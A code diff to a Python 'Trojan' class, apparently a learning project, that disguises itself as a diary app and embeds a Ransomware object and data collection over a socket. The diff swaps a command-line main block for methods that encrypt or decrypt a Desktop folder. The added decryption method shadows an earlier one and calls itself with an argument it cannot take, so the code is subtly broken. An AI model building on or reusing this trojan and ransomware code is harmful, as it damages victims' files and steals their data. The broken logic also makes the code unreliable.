@@ -142,6 +142,7 @@ class Trojan:
         self._port = port
         self._socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         self.ransomware = Ransomware('EmbeddedRansomware')
+        self._isencrypted = False
 
     @property
     def host(self):
@@ -189,18 +190,17 @@ class Trojan:
         """ Execute the decryption functionality."""
         self.ransomware.decrypt_files_in_folder(path)
 
-if __name__ == '__main__':
-    logging.basicConfig(level=logging.DEBUG)
 
-    # Initialize trojan application that acts like a diary and includes ransomware.
-    trojan = Trojan('localhost', 27000)
-
-    if len(sys.argv) > 1:
-        if sys.argv[1] == 'encrypt':
-            trojan.execute_ransomware(os.path.expanduser("~/Desktop/python-trojan-master"))
-        elif sys.argv[1] == 'decrypt':
-            trojan.execute_decryption(os.path.expanduser("~/Desktop/python-trojan-master"))
+    def execute_encryption(self):
+        if not self._isencrypted:
+            self.execute_ransomware(os.path.expanduser("~/Desktop/python-trojan-master"))
+            self._isencrypted = True
         else:
-            print("Usage: script.py [encrypt|decrypt]")
-    else:
-        trojan.collect_data()
+            print("Files alredy encrytpted")
+            
+    def execute_decryption(self):
+        if self._isencrypted:
+            self.execute_decryption(os.path.expanduser("~/Desktop/python-trojan-master"))
+            self._isencrypted = False
+        else:
+            print("Files are not encrytpted")
